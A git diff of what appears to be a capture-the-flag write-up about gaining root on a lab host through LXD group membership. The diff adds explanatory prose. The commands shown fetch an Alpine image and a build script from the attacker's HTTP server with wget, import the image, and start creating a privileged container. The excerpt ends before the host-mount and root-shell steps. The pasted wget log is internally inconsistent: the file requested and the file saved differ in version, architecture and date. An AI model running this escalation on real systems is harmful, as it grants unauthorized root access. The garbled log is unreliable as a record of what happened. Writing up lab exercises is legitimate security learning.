@@ -166,9 +166,7 @@ So I checked GTFO Bins for access to root.
 
 So here we are creating a privileged container and using it to gain root access.
 
-First we need to build a local image so I have cloned this `https://github.com/saghul/lxd-alpine-builder` via git clone
-
-
+First we need to build a local image so I have cloned this `https://github.com/saghul/lxd-alpine-builder` via git clone and started the python http server so that I can download the image to the machine.
 
 ```
 john@exploitable:~$ wget http://192.168.132.11:80/alpine-v3.13-x86_64-20210218_0139.tar.gz
@@ -192,7 +190,6 @@ Saving to: ‘alpine-v3.25-i686-20261219_1538.tar.gz’
 alpine-v3.25-i686-20261219_1538.tar.gz          100%[====================================================================================================>]   3.84M   669KB/s    in 6.1s    
 
 2026-12-19 10:10:01 (646 KB/s) - ‘alpine-v3.25-i686-20261219_1538.tar.gz’ saved [4022349/4022349]
-
 john@exploitable:~$ wget http://192.168.132.11:80/build-alpine                          
 --2026-12-19 10:10:06--  http://192.168.132.11/build-alpine
 Connecting to 192.168.132.11:80... connected.
@@ -203,7 +200,11 @@ Saving to: ‘build-alpine’
 build-alpine                                    100%[====================================================================================================>]   7.88K  --.-KB/s    in 0.009s  
 
 2026-12-19 10:10:06 (866 KB/s) - ‘build-alpine’ saved [8064/8064]
+```
 
+Here we are basically importing the image and then creating a privileged container and mounting the host filesystem and strating the container and starting a shell so that it spawns as root.
+
+```
 john@exploitable:~$ lxc image import ./alpine*.tar.gz --alias x
 Image imported with fingerprint: 3407a53a9ff1ac077d8fee7959922f3431fec348e85f3776d31cf3f8820ad334
 john@exploitable:~$ lxc init x x -c security.privileged=true
